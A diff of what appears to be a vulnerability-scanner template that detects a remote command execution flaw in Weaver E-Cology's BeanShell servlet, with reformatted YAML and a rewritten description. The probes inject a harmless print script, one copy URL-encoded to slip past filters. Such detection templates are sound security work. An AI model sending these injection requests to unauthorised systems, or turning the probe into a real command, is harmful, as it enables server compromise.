@@ -4,8 +4,8 @@ info:
   name: Weaver E-Cology BeanShell - Remote Command Execution
   author: SleepingBag945
   severity: critical
-  description: |
-    Weaver BeanShell contains a remote command execution vulnerability in the bsh.servlet.BshServlet program.
+  description: |-
+    A critical vulnerability in Weaver E-Cology's BeanShell component allows unauthorized command execution on the server. This could lead to full system compromise. The IT team should immediately update the software to a patched version.
   classification:
     cpe: cpe:2.3:a:weaver:e-cology:*:*:*:*:*:*:*:*
   metadata:
@@ -18,29 +18,29 @@ info:
   tags: beanshell,rce,weaver,vuln
 
 http:
-  - raw:
-      - |
-        POST /weaver/bsh.servlet.BshServlet HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded
+- raw:
+  - |
+    POST /weaver/bsh.servlet.BshServlet HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded
 
-        bsh.script=print%28%22{{randstr}}%22%29%3B
-      - |
-        POST /weaver/bsh.servlet.BshServlet HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/x-www-form-urlencoded
+    bsh.script=print%28%22{{randstr}}%22%29%3B
+  - |
+    POST /weaver/bsh.servlet.BshServlet HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/x-www-form-urlencoded
 
-        %62%73%68%2e%73%63%72%69%70%74=%70%72%69%6e%74%28%22{{randstr}}%22%29%3b
+    %62%73%68%2e%73%63%72%69%70%74=%70%72%69%6e%74%28%22{{randstr}}%22%29%3b
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        regex:
-          - "BeanShell Test Servlet"
-          - "(?i)<pre>(\n.*){{randstr}}"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - "BeanShell Test Servlet"
+    - "(?i)<pre>(\n.*){{randstr}}"
+    condition: and
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a00473045022019fc75289e05fcb5dc857865735888c8e5c891b4570384269ec7df757d8bd124022100c9b0f023bc409b3f3a3b02865b9338fb463e5193c841cc4ef4808053f848d07e:922c64590222798bb761d5b6d8e72950
